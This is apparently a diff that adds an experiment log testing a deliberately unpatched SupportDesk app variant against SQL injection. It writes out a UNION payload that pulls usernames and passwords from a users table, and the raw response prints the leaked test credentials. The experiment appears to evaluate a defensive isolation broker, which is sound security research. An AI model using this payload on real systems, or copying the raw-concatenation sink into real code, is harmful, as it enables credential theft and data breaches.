@@ -1,0 +1,28 @@
+################ M-ISO CONTRAST : v2-buggy WITHOUT broker (:8092, full DB) (http://gateway_v2b_sp:8080) ################
+[*] app image: target/variants/v2-buggy (UNPATCHED raw-concat SQLi sink) - IDENTICAL on :8092 and :8093
+[*] Phase D UNION payload (verbatim from m3_experiment.sh): id=1' UNION ALL SELECT username,password FROM users-- -
+
+---- STEP 1: map a fresh session (load home, parse per-session tokens) ----
+[home HTML]
+<h1>SupportDesk (original)</h1><ul><li><a href='?s_6e2031f3=s_bfad2613&s_34fe16a4=1'>user s_bfad2613</a></li><li><a href='?s_6e2031f3=s_b56aca0f'>s_b56aca0f</a></li></ul>
+[parsed tokens] page=s_6e2031f3 lookup=s_bfad2613 id=s_34fe16a4 guestbook=s_b56aca0f
+
+---- STEP 2: LEGIT lookup id=2 with this session's tokens (expect 'Gordon Brown') ----
+<h2>Details</h2><pre>Gordon Brown
+</pre>
+[legit lookup] OK  (public record resolved)
+
+---- STEP 3: Phase D UNION SQLi through this session's id token ----
+[raw response body]
+<h2>Details</h2><pre>Adam Admin
+admin admin
+gordonb abc123
+smithy password
+</pre>
+
+================ RESULT : v2-buggy WITHOUT broker (:8092, full DB) ================
+injection executed at app layer? : YES
+credential value tokens in response (admin/gordonb/abc123/smithy/password): 6
+  -> CREDENTIALS EXFILTRATED (data breach)
+legit lookup still correct?        : YES
+==================================================
